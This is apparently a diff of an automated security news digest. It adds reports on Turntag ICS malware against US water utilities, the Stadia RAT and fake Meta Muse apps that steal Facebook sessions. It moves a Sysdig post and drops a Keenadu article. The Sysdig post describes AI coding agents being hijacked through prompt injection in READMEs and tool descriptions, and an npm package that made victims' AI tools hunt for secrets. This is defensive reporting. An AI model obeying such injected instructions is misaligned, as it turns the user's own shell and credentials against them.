@@ -1,8 +1,84 @@
-# CI Overwatch digest: 2026-12-19 09:12 PHT
-454 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
+# CI Overwatch digest: 2026-12-19 19:50 PHT
+441 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
 Evidence flags show where each record came from and how complete it is, not whether the claims are true. first-party = the vendor's or an official body's own feed; press = independent outlet; aggregator = a Google News search result; N sources = distinct feeds covering the story; text = full text saved, excerpt only, or no text saved.
 
-## Attacks, Breaches & Threat Intel (454)
+## Attacks, Breaches & Threat Intel (441)
+### [Never-before-seen cyberweapon used in US water system attacks](https://www.theregister.com/security/2026/12/19/never-before-seen-cyberweapon-used-in-us-water-system-attacks/5317848)
+2026-12-19 · The Register Security
+Evidence: press · single source · full text
+
+> The number of known malware strains designed to disrupt critical industrial systems hit double digits this year, with a newly discovered cyberweapon used in Iran-linked attacks...
+
+The number of known malware strains designed to disrupt critical industrial systems hit double digits this year, with a newly discovered cyberweapon used in Iran-linked attacks on US water systems. Operational technology (OT) security firm Dragos spotted the tenth known strain of industrial control system (ICS) malware and named it Turntag. “Turntag can be used against all controllers, anywhere, indiscriminately, as long as they don't have security controls enabled, and it can be reached from the internet, which the ones that they targeted were,” Dragos’ adversary hunter Jay Deen told The Register. Deen focuses on Middle Eastern threat groups targeting OT infrastructure worldwide and describes Turntag as a relatively “low-sophistication” piece of malware: just two Python scripts totaling 400 lines of code. “It could be written by hand, but they probably did use an LLM to help them build it,” he told us. But low sophistication doesn’t make it ineffective. The malware doesn’t require any vulnerability to exploit, nor does it need controller management credentials. It searches for industrial controllers reachable from the internet and abuses the same native industrial protocol functions that legitimate operators use. In July 2026, a new threat group that Dragos calls Struvite targeted more than 2,000 internet-exposed Rockwell Automation programmable logic controllers (PLCs) across multiple countries, including the US, in a campaign that involved its Turntag malware. “What we saw behind the scenes: up to 100 [water utilities] were impacted,” Deen said. “And then we started seeing reports coming not just in the US water utilities, but beyond that. So we were liaising with the UK government and some of the power infrastructure that [has been] hit.” ICS malware: Stuxnet to Turntag Malware expressly designed to target industrial control systems and operational technology is a rare breed – there have only been 10 of these malicious tools ever discovered, compared to well over 1 billion unique IT malware samples with hundreds of thousands of new variants discovered every single day. However, unlike their IT counterparts, which do things like encrypt data and steal login credentials, OT and ICS malware are cyberweapons that connect the digital and physical worlds. They can cause real-world physical damage and threaten essential services, or even human safety. Researchers largely consider Stuxnet, discovered in 2010, to be the first industrial cyberweapon. It was reportedly developed in a joint operation between the US and Israel to sabotage Iran's uranium-enrichment centrifuges. In 2024, researchers discovered two new ICS-specific malware variants dubbed Fuxnet and FrostyGoop. Both were used in the Russia-Ukraine war, shutting off heat to more than 600 apartment buildings in Ukraine in one instance, and jamming communications to gas, water, and sewage network sensors in Moscow in the other. Historically, ICS malware has been time consuming and difficult to build, requiring deep operational tech knowledge and even deeper pockets. “But at number 10 and even number nine with FrostyGoop, they took a lot less effort to operationalize and have an effect in a real life situation,” Deen said. “These malware are becoming more accessible, and they're lowering the barrier of sophistication to what adversaries can then enter into the ICS landscape.” Meet Struvite In a December report, Dragos identified the threat group behind the Turntag malware campaign as Struvite. According to the OT threat hunters, the group has been targeting internet-exposed PLCs since March. In April, the FBI, CISA, and other federal agencies warned that Iranian-affiliated groups had escalated their intrusions into critical US water and energy facilities, in some cases disrupting operations by targeting internet-exposed PLCs, including Rockwell Automation's Allen-Bradley devices. While Dragos does not attribute cyberattacks to specific individuals or nation-states, it does say that Struvite has “directly impacted the water, oil and natural gas, and electric sectors throughout 2026,” and the report notes that Struvite’s Turntag malware campaign targeting PLCs does coincide with intrusions at more than 100 water utilities across the US. Security researchers have blamed these water system attacks on Iran, and attributed the PLC compromises to CyberAv3ngers, a hacktivist crew linked to Iran's Islamic Revolutionary Guard Corps (IRGC). Dragos, however, says CyberAv3ngers overlaps with the group it tracks as Bauxite, while tracking Struvite separately based on their respective OT and ICS threat profiles. One week, two waves The July water attacks ran in two waves over one week, according to Dragos’ reporting. Between July 26 and 27, miscreants compromised internet-exposed Rockwell Automation MicroLogix 1100 and 1400 controllers, changing passwords and IP addresses, which caused operators to lose visibility and control over the devices. While Dragos wasn’t able to analyze the tooling used in this first wave, the OT threat hunters say it was likely based on EtherSploit/IP, a publicly available ICS security exploitation tool designed to interact with Rockwell Automation MicroLogix controllers. The attacks targeted water and wastewater systems in at least 12 states, according to public reporting cited by Dragos. Then, between July 28 and 31, a second wave of attacks by the same attackers, this time using Turntag, hit about 300 CompactLogix controllers. Around 97 percent of the targeted controllers had at least one value altered. “This activity did not attempt to lock operators out of the controllers. Instead, Turntag modified configured values on the targeted CompactLogix controllers, which would likely have continued to run with the new values in place,” the report says. “While the first wave removed operators' view and control, the second targeted the process's integrity.” In November, a hacktivist persona calling itself The American Reckoning released a set of artifacts it claimed were tied to the July 2026 water attacks. Dragos analyzed them, and assessed “with high confidence” that they were real and used in the July campaign targeting internet-exposed Rockwell Automation PLCs. It has since designated the scripts as ICS malware called Turntag. The threat group hasn’t disappeared. “The characteristics of the attack chain is: reconnaissance, enumeration, development, and attack,” Deen said, describing Struvite’s pattern. “We saw them doing reconnaissance earlier in the year, moving into enumeration, and then into attack in July. And we're starting to see them doing reconnaissance again as of late November. So at some point, we will likely see another attack attempt. I can't predict the future, but it's likely that they will operationalize again.” ®
+
+### [The RAT is out of the bag. (Research Saturday)](https://thecyberwire.com/podcasts/research-saturday/454/notes)
+2026-12-19 · CyberWire Daily
+Evidence: press · single source · full text
+
+> Researchers at Varonis Threat Labs found that Stadia combines credential and cryptocurrency theft with powerful remote access capabilities, including hidden desktop control,...
+
+Today we are joined by Daniel Kelley, Senior Security Researcher from Varonis’ Threat Labs team, discussing StealC Is Back, and This Time It’s a RAT. Four months after law enforcement disrupted the StealC infostealer operation through Operation Endgame, its seller has resurfaced with Stadia, a more expansive remote access trojan built using StealC’s original code.
+
+Researchers at Varonis Threat Labs found that Stadia combines credential and cryptocurrency theft with powerful remote access capabilities, including hidden desktop control, command execution, file management, and process monitoring. The investigation reveals how quickly cybercriminal operations can rebuild after a takedown and highlights key indicators organizations can monitor to detect and defend against the new threat.
+
+The research and executive brief can be found here:
+
+StealC Is Back, and This Time It’s a RAT
+
+### [Five Fake Meta Muse Apps on Apple's App Store Hijack Facebook Accounts Despite 2FA](https://thehackernews.com/2026/12/five-fake-meta-muse-apps-on-apples-app.html)
+2026-12-19 · The Hacker News
+Evidence: press · single source · full text
+
+> Meta is introducing a new optional feature called Interests to its Muse artificial intelligence (AI) agent that lets it share users' interests and shopping preferences with...
+
+Meta is introducing a new optional feature called Interests to its Muse artificial intelligence (AI) agent that lets it share users' interests and shopping preferences with Facebook and Instagram.
+
+"This will help personalise your experience and show you better content, including more relevant ads and shopping recommendations," the social media giant said.
+
+The company has described Interests as a summary of a user's conversations with Muse, noting that it's rolling out the feature to work with partners and solicit user feedback. It also stressed that the content will not be used to serve personalized ads before March 31, 2027.
+
+The fundamental idea is that information gleaned from a user's chat with Muse will be used to deliver tailored content or ads they see on Facebook or Instagram. As an example, Meta said a user might see more Reels featuring scenic trails and ads about hiking gear if they have been chatting with Muse about hiking.
+
+In addition, Meta noted that users are in the driving seat, and that they have full visibility to edit or set rules that decide what kind of data Interests may or may not share with its other apps. Users can manage Interests by opening the connector in Settings, or disconnect it entirely to stop sharing.
+
+"Interests files are focused on tastes and preferences, and highly personal information is excluded," Meta added. "Interests is enabled for new users by default, but all users can choose to enable or disable Interests at any time."
+
+The development comes as Meta has begun testing with outside users a more private version of Muse where even the company cannot access the contents of users' conversations, according to Axios.
+
+Fake Meta Muse Apps Steal Facebook Credentials
+
+It also coincides with the discovery of five fake apps impersonating Meta Muse on Apple's App Store that are used to steal users' Facebook accounts, according to security researcher Hussein Saleh. The activity mirrors a prior wave that involved the use of iOS apps impersonating Meta's Ad Manager to steal Facebook account data.
+
+The apps, which all run from the same backend, are listed below. They have all been removed from the App Store as of writing.
+
+Muse Agent - Advertisers (Bundle ID: com.elinorfairmont.museagentchatads)
+
+Agen AI – Profit Tracker (Bundle ID: com.dragon.agenprofit)
+
+Business Manager Pilot AI (Bundle ID: com.businesspopup.pilot)
+
+Muse: AI Agent - AI Assistant (Bundle ID: com.muse.companion)
+
+Muse Ai Prompt Helper: Agent (Bundle ID: com.nine.mice.assistant)
+
+"Each app passes Apple's review looking like a harmless AI tool, then a server flips it into a Meta login that loads the real Facebook sign-in and keeps the session," Saleh said. "Search the App Store for 'Muse,' 'Facebook,' or 'ads manager' and the paid result at the top can be one of them, carrying Meta's real Muse logo but published by someone who is not Meta."
+
+The fact that the Meta login is a remote configuration is why it's able to bypass Apple's app review process. Once it lands on the App Store, it switches its behavior in real-time to phone an external server ("support-url.fly.dev") and retrieve a Facebook login kit.
+
+The login page features a "Log in to with Facebook" button that, when clicked, opens a real Facebook login page where users can enter their credentials. But because the login screen opens as a browser window within the app, the instant the user signs in, their session information is captured and sent to the operator's server.
+
+"With that live session, the attacker is already logged into your Facebook on their own machine, without your password and without tripping two-factor again, because the session was minted after the genuine login," Saleh explained.
+
+"From there they reach whatever the account controls: Pages, ad accounts and their budgets, and linked Instagram and WhatsApp through the Accounts Center. Two-factor does not stop this, because it is spent before the session is taken, which is also why simply changing your password may not be enough."
+
+Evidence indicates that the activity is powered by an industrial phishing service that allows an operator to register, add an app by bundle ID, upload a hosted screen, and turn it on in real-time from a centralized dashboard hosted at "support-url.fly.dev."
+
+"Its own front-end, in Vietnamese, describes a product that other people can sign up for, as the control-panel pages above show: open registration, one dashboard per account, an app added by bundle id, a hosted screen per app, switched on in real time," according to Saleh.
+
+"The admin interface is in Vietnamese, which lines up with Vietnamese seller names seen across the broader set of these apps."
+
+The operation's possible Vietnamese origins once again highlight how threat actors operating in the region orchestrate various schemes to obtain unauthorized access to victims' Facebook accounts. Users who have downloaded one of the aforementioned apps are advised to uninstall them with immediate effect, sign out of other sessions from a trusted device, and change their account passwords.
+
 ### [Barracuda email gateways are under attack again; this time, attackers can erase the logs](https://www.csoonline.com/article/4263329/barracuda-email-gateways-are-under-attack-again-this-time-attackers-can-erase-the-logs.html)
 2026-12-18 · CSO Online · Barracuda
 Evidence: press · 2 sources · full text
@@ -2921,6 +2997,10 @@ Fireworks AI discloses new breach after cloud provider hack
 
 Energy giant ENGIE discloses data breach affecting customers
 
+### [Deloitte data breach exposed info of nearly 390,000 employees](https://news.google.com/rss/articles/CBMisgFBVV95cUxQX2JnWFdnZ2c4TVRzOHZtbzVHZHpHYk9zM2pDUU5CS3FhUzZVbUZSMWZ6eGhzNG1sWE1DZ2xzUmMtZmU3bUN3WmtKUXVYMzdMZUdiNXp4ZVozX05LeUxSb3JvYkU1cHcxdXp0QVdKVDJlZkpVNW92SXh2eEpROW9KVWVGUmhPazJqVVB0TmdkODhoYjVxWVFPZ0xCc3RDUHpoRDNtMVRHSFA5M1BkRUNqbmZn0gG3AUFVX3lxTE1lRlhadGpyUElocHRheTVrUzhoTjhRMm1MNExRV0R3RVZ3eFV3TnJxLUhBTXI1UG8xRW41TGN2N24ycEprUGd0QXgzMlVGdG5XUUN3NEk3WDdaUXdBYU1tZmc5UWVNUTJKbXFzVGdweTVoUGxZN3YwS1QzZnNKT2tLdXJnVmJNS1kxd2RSMm85aEJoZjN1VmVOV0JRZjYxVlByWllDLWlWdWRHVlpWLWxyR2IySjgwVQ?oc=5)
+2026-12-18 · Google News: Deloitte · Deloitte
+Evidence: aggregator · single source · no text
+
 ### [Cloaked phishing kit built for live vishing calls targets customers of some 40 banks](https://www.helpnetsecurity.com/2026/12/18/vishing-phishing-kit-us-uk-banks/)
 2026-12-18 · Help Net Security
 Evidence: press · single source · full text
@@ -3807,6 +3887,80 @@ References SANS Institute - FOR578: Cyber Threat Intelligence Curriculum & GIAC 
 
 (c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.
 
+### [Why your coding agent looks like a C2 implant](https://www.sysdig.com/blog/why-your-coding-agent-looks-like-a-c2-implant)
+2026-12-18 · Falco / Sysdig Blog · Falco / Sysdig
+Evidence: first-party · single source · full text
+
+> In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections
+
+I recently joined a panel on AI agent security with the VP and Head of AI Security at Sapiens, Matt Adams, at the Ground Truth London event. The discussion helped sharpen my own mental model of AI agentic security, and to see firsthand how much variation there is amongst organizations and their approach to AI security. In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections.
+
+My take is that we must treat a coding agent as an untrusted actor using a trusted identity, and anchor the controls and records we rely on outside its loop. Starting from what a coding agent really does, look at how it fails, and where the controls and records can sit so that they still hold up when the agent gets it wrong.
+
+What a coding agent really does
+
+Strip away the AI branding and look at what we install when we adopt an agentic harness: a local process with access to the shell, the filesystem, and the user's credentials. This harness packages local context, sends it over HTTPS to a remote endpoint, gets structured instructions back, runs them, and feeds the output into the next turn.
+
+If you are familiar with offensive tooling, this looks similar to a C2 implant. A command-and-control (C2) implant runs on a host, beacons out over normal web traffic, runs commands through local modules, and sends back the output. A coding agent runs the same loop, with its control plane behind the model provider's API.
+
+The obvious difference is who sits at the other end and how the program ends up on your machine. For an agent, the other end is, hopefully, a legitimate model provider, but the key point here is that whoever can assign the agent tasks inherits its reach: the shell, the files, and the credentials of the user who runs it. This analogy has limits; an agent is not malware, and it usually does what we ask. But I think it is useful to highlight the risks we accept when we install agents.
+
+Unsurprisingly, attackers have started to experiment with the victim's own agents. In the s1ngularity supply chain attack of August 2025, a malicious Nx package on npm prompted the AI command-line tools already on the victims' machines to search the filesystem for secrets and configuration files. The technique was crude, but it shows attackers are experimenting with using the agents that we already run.
+
+Mistake or hijacking?
+
+If whoever tasks the agent inherits its reach, the next question is how the agent ends up doing something we did not want. For agents, the risks come down to two broad cases:
+
+Misinterpretation is easy to picture. Ask a colleague to "clean up the test environment," and shared context sets the limits without anyone saying them. Ask an agent, and it fills the gaps with its best statistical guess. Better models and more context will make that gap smaller, but I do not think they will close it. Natural language is ambiguous, and that ambiguity is both what makes agents useful and where much of the new risk comes from. If we had to state every constraint formally, we would lose the convenience that made us adopt agents in the first place.
+
+Hijacking comes from a missing separation between instructions and data. Models read trusted instructions and untrusted content in the same token stream, so code comments, issues, READMEs, web pages, and MCP tool descriptions can all steer what the agent does. In the C2 frame, this is indirect remote command execution over a trusted channel. When OpenAI described its defenses for ChatGPT Atlas in late 2025, it said that prompt injection "is unlikely to ever be fully 'solved.'"
+
+Both failures come from basic properties of the models, so we should expect them to be a possibility with any model that we can use today. You cannot filter every injected instruction or rule out every misreading, so the useful question is where to put the controls that still hold when the agent gets it wrong.
+
+A layered view of the agentic deployment
+
+If a failure cannot be removed inside the agent, the answer has to come from the architecture around it. The controls we lean on should be the ones that do not depend on the model being right.
+
+Architectural patterns such as Simon Willison's lethal trifecta and Meta's Agents Rule of Two, or running the agent in a contained environment, are the best way to limit what a failure can cost before it happens. But the safest agent is often the least useful one, so we tend to accept some degree of risk on purpose. Whatever architecture we choose, we still need layers that govern what the agent does and detect when an accepted risk turns into an incident.
+
+When building a detection and control strategy, I find it useful to look at where each component of the agentic loop runs. The picture above shows two boundaries: what we control, and what depends on the model being right.
+
+The model sits outside our control. Unless we host it ourselves, it is a black box, and we rely on the provider's safety training and guardrails to make it refuse harmful actions. These are a necessary filter, but a non-deterministic one: they lower the odds of a harmful action, but they cannot guarantee a refusal, and an attacker can rephrase until one gets through.
+
+The agent harness, such as Claude Code, Codex CLI, or Gemini CLI, runs on our endpoint, so we control its configuration. It writes the agent log: the user's request, the tool calls, and their results. Its controls are useful (system prompts, permission prompts, tool hooks, and sandboxes that the operating system enforces), but the harness sits inside the agent's loop, and two of its gaps are structural:
+
+First, the agent log records the tool calls that the agent intended, not the operating system activity those calls cause. In our report on AI agents, the agent log had no record of 82% of the credential files that the agent read, while the kernel recorded every read.
+
+Second, its strongest gate, a human in the loop, is often skipped. In our data, 61% of tool calls ran with no human approval, most of them in auto mode where a classifier model reviews actions and blocks the ones it judges risky. So the gate depends on a model again, and recent Claude Code versions start in auto mode by default.
+
+The rest of the picture sits outside the loop and does not depend on the model: the kernel on the same endpoint, an optional AI gateway on the path to the model provider, and the company systems whose audit logs record what the agent reached.
+
+Outside the agent's loop
+
+Each of these three approaches sees a different part of what the agent does. The AI gateway sits closest to the loop: It is a proxy that the organization runs between the harness and the model provider. The agent cannot edit its record, and it is one place to apply policy to every model turn, such as data loss prevention, a list of allowed models, or budgets. Claude Code, for example, can be set to refuse any session that does not go through the company gateway. But the gateway sees only what the harness sends: the tool calls that the model proposes and the results that the harness reports back, not what those calls did on the endpoint.
+
+The kernel sits closest to what actually happens on the endpoint, and it does not depend on which model drives the agent. A local model, or a tool that is not set to use the gateway, never shows up in the gateway's record. The kernel still sees it: every process start, file open, and network connection passes through it, whether you watch it with eBPF on Linux, Apple's Endpoint Security framework on macOS, or kernel callbacks and ETW on Windows. That gives it three properties that the model, the guardrails, and the harness do not have:
+
+It cannot be prompt-injected. An instruction in a README cannot convince the kernel to skip an execve or a file open.
+
+It sees the whole process tree. Child binaries, spawned scripts, and native CLI tools that read credentials on their own are all recorded, so a blocked action cannot be rerouted through another tool without the kernel seeing it.
+
+It enforces deterministically. If a policy says an agent's process tree must not read SSH keys or connect to an unknown host, the kernel can block or stop it at machine speed, without waiting for a model to reconsider.
+
+The company systems complete the picture. Their audit logs record what the agent reached and what changed. No single component is enough. The kernel cannot tell what the user asked for, the gateway cannot see what ran, and the audit logs cannot tell the agent from the user. The kernel record is what closes these gaps. It names the agent's process tree and the account it ran under, so we can line it up against the identity and timestamps in the audit logs and see which actions came from the agent and which came from the person. To govern agents, we need all three of them. The agent log says what was asked, the kernel what ran, and the audit logs what the agent reached. Only together do they distinguish a requested action from a hijacked one.
+
+Controls that hold up when the agent is wrong
+
+A coding agent runs the same loop as a C2 implant, with the identity and the reach of the user who runs it. It will sometimes misread what we asked, and someone else will sometimes steer it, because both failures come from how the models work. Architectural patterns can limit what a failure costs, but most useful deployments still accept some of that risk.
+
+That leaves the question of which controls and which records to trust. The model, its guardrails, and the harness sit inside the agent's loop. They are useful, but they can fail together with the model, and they write their own record. The AI gateway, the kernel, and the company systems sit outside the loop and do not depend on the model being right. None of them sees the whole picture alone, but together they can tell you which actions were requested and which are the result of hijacking.
+
+My takeaway is to treat the agent as a untrusted actor that uses a trusted identity. Keep the agent log for intent, but put the controls you rely on and the records you investigate with outside its loop, and read them together so every action is tied to an action and the person it acted on behalf of.
+
+Get the complete kit for defending AI
+
+Seven free resources, all yours.
+
 ### [How to Build a Threat Actor Profile for Your Organization](https://www.recordedfuture.com/blog/threat-actor-profiling-guide-recorded-future)
 2026-12-18 · Recorded Future · Recorded Future
 Evidence: first-party · single source · full text
@@ -3962,80 +4116,6 @@ Through continuous threat actor tracking. Teams watch each actor's infrastructur
 What tools are used in threat actor profiling?
 
 Many teams combine external threat intelligence, SIEM and EDR for internal telemetry, SOAR for automation, malware sandboxes, and open-source intelligence (OSINT). Many store profiles in a TIP and map TTPs to MITRE ATT&CK. Recorded Future integrates with these tools, including TIPs, to deliver real-time intelligence into existing workflows.
-
-### [Why your coding agent looks like a C2 implant](https://www.sysdig.com/blog/why-your-coding-agent-looks-like-a-c2-implant)
-2026-12-18 · Falco / Sysdig Blog · Falco / Sysdig
-Evidence: first-party · single source · full text
-
-> In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections
-
-I recently joined a panel on AI agent security with the VP and Head of AI Security at Sapiens, Matt Adams, at the Ground Truth London event. The discussion helped sharpen my own mental model of AI agentic security, and to see firsthand how much variation there is amongst organizations and their approach to AI security. In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections.
-
-My take is that we must treat a coding agent as an untrusted actor using a trusted identity, and anchor the controls and records we rely on outside its loop. Starting from what a coding agent really does, look at how it fails, and where the controls and records can sit so that they still hold up when the agent gets it wrong.
-
-What a coding agent really does
-
-Strip away the AI branding and look at what we install when we adopt an agentic harness: a local process with access to the shell, the filesystem, and the user's credentials. This harness packages local context, sends it over HTTPS to a remote endpoint, gets structured instructions back, runs them, and feeds the output into the next turn.
-
-If you are familiar with offensive tooling, this looks similar to a C2 implant. A command-and-control (C2) implant runs on a host, beacons out over normal web traffic, runs commands through local modules, and sends back the output. A coding agent runs the same loop, with its control plane behind the model provider's API.
-
-The obvious difference is who sits at the other end and how the program ends up on your machine. For an agent, the other end is, hopefully, a legitimate model provider, but the key point here is that whoever can assign the agent tasks inherits its reach: the shell, the files, and the credentials of the user who runs it. This analogy has limits; an agent is not malware, and it usually does what we ask. But I think it is useful to highlight the risks we accept when we install agents.
-
-Unsurprisingly, attackers have started to experiment with the victim's own agents. In the s1ngularity supply chain attack of August 2025, a malicious Nx package on npm prompted the AI command-line tools already on the victims' machines to search the filesystem for secrets and configuration files. The technique was crude, but it shows attackers are experimenting with using the agents that we already run.
-
-Mistake or hijacking?
-
-If whoever tasks the agent inherits its reach, the next question is how the agent ends up doing something we did not want. For agents, the risks come down to two broad cases:
-
-Misinterpretation is easy to picture. Ask a colleague to "clean up the test environment," and shared context sets the limits without anyone saying them. Ask an agent, and it fills the gaps with its best statistical guess. Better models and more context will make that gap smaller, but I do not think they will close it. Natural language is ambiguous, and that ambiguity is both what makes agents useful and where much of the new risk comes from. If we had to state every constraint formally, we would lose the convenience that made us adopt agents in the first place.
-
-Hijacking comes from a missing separation between instructions and data. Models read trusted instructions and untrusted content in the same token stream, so code comments, issues, READMEs, web pages, and MCP tool descriptions can all steer what the agent does. In the C2 frame, this is indirect remote command execution over a trusted channel. When OpenAI described its defenses for ChatGPT Atlas in late 2025, it said that prompt injection "is unlikely to ever be fully 'solved.'"
-
-Both failures come from basic properties of the models, so we should expect them to be a possibility with any model that we can use today. You cannot filter every injected instruction or rule out every misreading, so the useful question is where to put the controls that still hold when the agent gets it wrong.
-
-A layered view of the agentic deployment
-
-If a failure cannot be removed inside the agent, the answer has to come from the architecture around it. The controls we lean on should be the ones that do not depend on the model being right.
-
-Architectural patterns such as Simon Willison's lethal trifecta and Meta's Agents Rule of Two, or running the agent in a contained environment, are the best way to limit what a failure can cost before it happens. But the safest agent is often the least useful one, so we tend to accept some degree of risk on purpose. Whatever architecture we choose, we still need layers that govern what the agent does and detect when an accepted risk turns into an incident.
-
-When building a detection and control strategy, I find it useful to look at where each component of the agentic loop runs. The picture above shows two boundaries: what we control, and what depends on the model being right.
-
-The model sits outside our control. Unless we host it ourselves, it is a black box, and we rely on the provider's safety training and guardrails to make it refuse harmful actions. These are a necessary filter, but a non-deterministic one: they lower the odds of a harmful action, but they cannot guarantee a refusal, and an attacker can rephrase until one gets through.
-
-The agent harness, such as Claude Code, Codex CLI, or Gemini CLI, runs on our endpoint, so we control its configuration. It writes the agent log: the user's request, the tool calls, and their results. Its controls are useful (system prompts, permission prompts, tool hooks, and sandboxes that the operating system enforces), but the harness sits inside the agent's loop, and two of its gaps are structural:
-
-First, the agent log records the tool calls that the agent intended, not the operating system activity those calls cause. In our report on AI agents, the agent log had no record of 82% of the credential files that the agent read, while the kernel recorded every read.
-
-Second, its strongest gate, a human in the loop, is often skipped. In our data, 61% of tool calls ran with no human approval, most of them in auto mode where a classifier model reviews actions and blocks the ones it judges risky. So the gate depends on a model again, and recent Claude Code versions start in auto mode by default.
-
-The rest of the picture sits outside the loop and does not depend on the model: the kernel on the same endpoint, an optional AI gateway on the path to the model provider, and the company systems whose audit logs record what the agent reached.
-
-Outside the agent's loop
-
-Each of these three approaches sees a different part of what the agent does. The AI gateway sits closest to the loop: It is a proxy that the organization runs between the harness and the model provider. The agent cannot edit its record, and it is one place to apply policy to every model turn, such as data loss prevention, a list of allowed models, or budgets. Claude Code, for example, can be set to refuse any session that does not go through the company gateway. But the gateway sees only what the harness sends: the tool calls that the model proposes and the results that the harness reports back, not what those calls did on the endpoint.
-
-The kernel sits closest to what actually happens on the endpoint, and it does not depend on which model drives the agent. A local model, or a tool that is not set to use the gateway, never shows up in the gateway's record. The kernel still sees it: every process start, file open, and network connection passes through it, whether you watch it with eBPF on Linux, Apple's Endpoint Security framework on macOS, or kernel callbacks and ETW on Windows. That gives it three properties that the model, the guardrails, and the harness do not have:
-
-It cannot be prompt-injected. An instruction in a README cannot convince the kernel to skip an execve or a file open.
-
-It sees the whole process tree. Child binaries, spawned scripts, and native CLI tools that read credentials on their own are all recorded, so a blocked action cannot be rerouted through another tool without the kernel seeing it.
-
-It enforces deterministically. If a policy says an agent's process tree must not read SSH keys or connect to an unknown host, the kernel can block or stop it at machine speed, without waiting for a model to reconsider.
-
-The company systems complete the picture. Their audit logs record what the agent reached and what changed. No single component is enough. The kernel cannot tell what the user asked for, the gateway cannot see what ran, and the audit logs cannot tell the agent from the user. The kernel record is what closes these gaps. It names the agent's process tree and the account it ran under, so we can line it up against the identity and timestamps in the audit logs and see which actions came from the agent and which came from the person. To govern agents, we need all three of them. The agent log says what was asked, the kernel what ran, and the audit logs what the agent reached. Only together do they distinguish a requested action from a hijacked one.
-
-Controls that hold up when the agent is wrong
-
-A coding agent runs the same loop as a C2 implant, with the identity and the reach of the user who runs it. It will sometimes misread what we asked, and someone else will sometimes steer it, because both failures come from how the models work. Architectural patterns can limit what a failure costs, but most useful deployments still accept some of that risk.
-
-That leaves the question of which controls and which records to trust. The model, its guardrails, and the harness sit inside the agent's loop. They are useful, but they can fail together with the model, and they write their own record. The AI gateway, the kernel, and the company systems sit outside the loop and do not depend on the model being right. None of them sees the whole picture alone, but together they can tell you which actions were requested and which are the result of hijacking.
-
-My takeaway is to treat the agent as a untrusted actor that uses a trusted identity. Keep the agent log for intent, but put the controls you rely on and the records you investigate with outside its loop, and read them together so every action is tied to an action and the person it acted on behalf of.
-
-Get the complete kit for defending AI
-
-Seven free resources, all yours.
 
 ### [Stored Safely, Sent Anywhere: How Varonis Threat Labs Made Databases Leak Credentials](https://www.varonis.com/blog/oracle-neo4j-clickhouse-credential-leak)
 2026-12-18 · Varonis Blog · Varonis
@@ -7899,44 +7979,6 @@ Evidence: press · single source · no text
 2026-12-16 · Dark Reading
 Evidence: press · 3 sources · no text
 
-### [Germany warns Android users of Keenadu malware infections through device pop-ups](https://securityaffairs.com/205732/malware/germany-warns-android-users-of-keenadu-malware-infections-through-device-pop-ups.html)
-2026-12-16 · Security Affairs
-Evidence: press · 3 sources · full text
-
-> Only a clean firmware update can remove the malware
-
-Germany disrupts Keenadu’s control servers and alerts infected Android tablet owners. Only a clean firmware update can remove the malware.
-
-Germany’s BSI cut Keenadu’s control servers and now warns owners of infected Android tablets with a pop-up. The experts warn that only a clean firmware update removes the malware.
-
-“The Federal Office for Information Security (BSI ) is currently informing users directly on affected devices about malware infections for the first time.” reads the advisory published by BSI. “A pop-up message will appear immediately on the device, providing information about the situation. Those affected should definitely check the BSI website for further instructions. In this specific case, the BSI is informing users about an infection with… Keenadu malware.”
-
-Those affected should check the BSI website for further instructions. In this case, the malware is Keenadu. The notification message starts appearing on affected devices on December 16, 2026, and the BSI says it gets no access to the device’s data.
-
-BSI President Claudia Plattner explained the reason for this decision. She said that cybercriminals are increasingly targeting mobile devices because people use them for many everyday activities. This makes smartphones and tablets attractive targets for attackers. She added that the new measure allows the BSI to warn victims immediately and provide them with support.
-
-The BSI first blocked the attackers’ access to infected devices. It did this by redirecting data traffic between the infected tablets and the attackers’ control servers to servers operated by the agency. This technique is known as sinkholing. As a result, attackers can no longer communicate with the infected devices or use this connection to deliver additional malware.
-
-“In the case of the Keenadu malware, the BSI (Federal Office for Information Security) redirects data traffic between infected devices and the attackers’ control servers to dedicated servers.” continues the advisory. “This sinkholing action means the attackers have already lost access to the malware, and no further malware can be downloaded via this route.”
-
-The BSI also sees the connection attempts from the infected devices. It passes them to the responsible internet service providers, who notify their customers. A government agency and your internet provider both knocking on your door is a hint to take it seriously.
-
-“Keenadu is Android malware that is predominantly pre-installed on inexpensive tablets from lesser-known manufacturers.” states the advisory. “Keenadu is capable of downloading additional malware that, among other things, engages in online advertising fraud, intercepts search queries, and grants attackers full access to infected devices.”
-
-The BSI took the measure in agreement with the Federal Commissioner for Data Protection and Freedom of Information. Deutsche Telekom Security GmbH supported it. The agency has also published a botnet profile on Keenadu and documentation on the technical procedure for reporting infected devices.
-
-“Affected systems can only be cleaned by installing a clean firmware update. Until then, affected users should refrain from further use of the system.” concludes the report. “Further information about the Keenadu malware and the technical procedure for reporting infected devices can be found in the associated documentation.”
-
-Keenadu is a sophisticated Android backdoor discovered in the firmware of tablets from several manufacturers. It appears to have been introduced during the device production process through a supply-chain compromise. Once active, it infects Android apps and allows attackers to remotely control devices, install additional malware, steal sensitive information and monitor user activity. Its modules can also hijack browser searches and carry out advertising fraud by generating fake clicks. Unlike ordinary malicious apps, Keenadu can be difficult to remove because it is embedded in the system firmware.
-
-In December 2024, the Federal Office for Information Security (BSI) announced a similar operation. The German Agency blocked communication between the 30,000 devices infected with the BadBox malware and the C2. The devices were all located in Germany, they were all using outdated Android versions.
-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(Security Affairs – hacking, Keenadu malware)
-
 ### [Germany Sends Security Alerts to Keenadu-Infected Android Devices Using the Backdoor Itself](https://thehackernews.com/2026/12/germany-sends-security-alerts-to.html)
 2026-12-16 · The Hacker News
 Evidence: press · 3 sources · full text
@@ -8617,28 +8659,6 @@ It's unclear who is behind the newly discovered attacks, and if they are financi
 
 "Behind that sat a C2 that releases payloads only to hosts it approves, re-keys every download and locks the implant to one machine. When the loader was blocked, the operator rebuilt it and tried again, three builds in nine days"
 
